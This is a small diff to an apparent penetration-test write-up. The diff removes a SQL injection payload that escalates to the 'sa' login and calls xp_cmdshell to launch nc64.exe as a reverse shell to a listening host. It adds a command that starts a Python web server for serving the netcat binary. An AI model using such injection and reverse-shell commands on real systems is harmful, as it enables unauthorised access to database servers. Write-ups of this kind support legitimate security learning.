@@ -327,11 +327,7 @@ Ill then run the query to download nc from my server
 
 https://github.com/int0x33/nc.exe/blob/master/nc64.exe
 
-
-
 ```python
-'; EXECUTE AS LOGIN = 'sa'; EXEC xp_cmdshell 'C:\ProgramData\nc64.exe -e cmd 192.168.211.2 1337'; -- -
+❯❯❯ python3 -m http.server 80
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 ```
-
-
-
